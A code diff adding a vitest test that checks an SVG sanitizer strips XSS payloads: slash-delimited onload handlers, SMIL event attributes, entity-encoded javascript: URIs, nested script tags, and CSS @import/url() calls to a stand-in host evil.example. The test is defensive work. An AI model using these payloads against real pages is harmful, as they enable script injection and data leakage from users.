@@ -1,6 +1,8 @@
 import os from 'node:os';
 import path from 'node:path';
 import { afterEach, describe, expect, it, vi } from 'vitest';
+import { generateSessionHandbook } from '../src/server/session/handbookGenerator.js';
+import { createSession } from '../src/server/session/sessionStore.js';
 import { getEffectiveVisualSettings, resetSettingsCache } from '../src/server/settingsStore.js';
 import {
   buildFallbackConceptSvg,
@@ -10,6 +12,7 @@ import {
   supportsNativeImageOutput,
   wrapSvgText,
 } from '../src/server/tools/visualTools.js';
+import { sanitizeSvg } from '../src/shared/svgSanitizer.js';
 
 describe('visualTools (D2 graceful degradation & editorial concept visuals)', () => {
   afterEach(() => {
@@ -406,5 +409,82 @@ describe('visualTools (D2 graceful degradation & editorial concept visuals)', ()
       else process.env.OPENAI_COMPATIBLE_BASE_URL = prevBase;
       resetSettingsCache();
     }
+  });
+
+  it('neutralizes advanced SVG XSS payloads (slash-delimited handlers, SMIL, entity-encoded URIs, CSS @import, nested script) and scopes fallback styles', () => {
+    const slashHandler = sanitizeConceptSvg('<svg/onload=alert(1)><rect width="10" height="10"/></svg>');
+    expect(slashHandler).toBeTruthy();
+    expect(slashHandler).not.toMatch(/onload/i);
+    expect(slashHandler).toContain('<rect');
+
+    const smilPayload = sanitizeConceptSvg(
+      '<svg><animate onbegin="alert(1)" attributeName="x"/><set attributeName="onmouseover" to="alert(1)"/><rect/></svg>'
+    );
+    expect(smilPayload).toBeTruthy();
+    expect(smilPayload).not.toMatch(/<animate|<set|onbegin|onmouseover/i);
+
+    const entityUriAndExternalUse = sanitizeConceptSvg(
+      '<svg><a xlink:href="&#106;avascript:alert(1)"><text>x</text></a><use href="data:image/svg+xml;base64,PHN2Zz4="/><use href="#safe-def"/></svg>'
+    );
+    expect(entityUriAndExternalUse).toBeTruthy();
+    expect(entityUriAndExternalUse).not.toMatch(/javascript:|data:image/i);
+    expect(entityUriAndExternalUse).toContain('href="#safe-def"');
+
+    const cssExfil = sanitizeConceptSvg(
+      '<svg><style>@import url("https://evil.example/x.css"); rect { fill: url(#grad-1); background: url(https://evil.example/leak); }</style><rect/></svg>'
+    );
+    expect(cssExfil).toBeTruthy();
+    expect(cssExfil).not.toContain('@import');
+    expect(cssExfil).not.toContain('evil.example');
+    expect(cssExfil).toContain('url(#grad-1)');
+
+    const nestedScript = sanitizeSvg(
+      '<svg><scr<script>ipt>alert(1)</scr</script>ipt><foreignObject><div>x</div></foreignObject><rect/></svg>'
+    );
+    expect(nestedScript).toBeTruthy();
+    expect(nestedScript).not.toMatch(/<script|foreignObject/i);
+
+    // Fallback SVG scopes its <style> selector so text styling never bleeds across the page
+    const fallbackSvg = buildFallbackConceptSvg({
+      title: 'Scoped Style Check',
+      metaphor: 'Ensures inline styles remain scoped to this SVG.',
+    });
+    expect(fallbackSvg).toMatch(/\.scav-concept-[a-f0-9]+\s+text\s*\{/);
+
+    // Handbook HTML export also strips <foreignObject> and slash-delimited handlers via canonical sanitizer
+    const session = createSession({
+      repoName: 'xss-check',
+      repoPath: '/tmp/xss-check',
+      isGitRepo: false,
+      topLevelTree: 'xss-check/',
+      topLevelEntries: [],
+      manifests: [],
+      recentMilestones: [],
+      recentTags: [],
+      topContributors: [],
+      detectedStack: [],
+      inspectedAt: new Date().toISOString(),
+    });
+    session.messages.push({
+      id: 'msg_xss',
+      role: 'assistant',
+      content: 'Visual check',
+      createdAt: new Date().toISOString(),
+      stage: 0,
+      visuals: [
+        {
+          id: 'vis_xss',
+          kind: 'concept-image',
+          title: 'Untrusted',
+          metaphor: 'Test',
+          svgMarkup:
+            '<svg/onload=alert(1)><foreignObject><body>hack</body></foreignObject><rect/></svg>',
+          isFallback: false,
+        },
+      ],
+    });
+    const html = generateSessionHandbook(session, 'html').content;
+    expect(html).not.toMatch(/onload\s*=/i);
+    expect(html).not.toMatch(/<foreignObject/i);
   });
 });
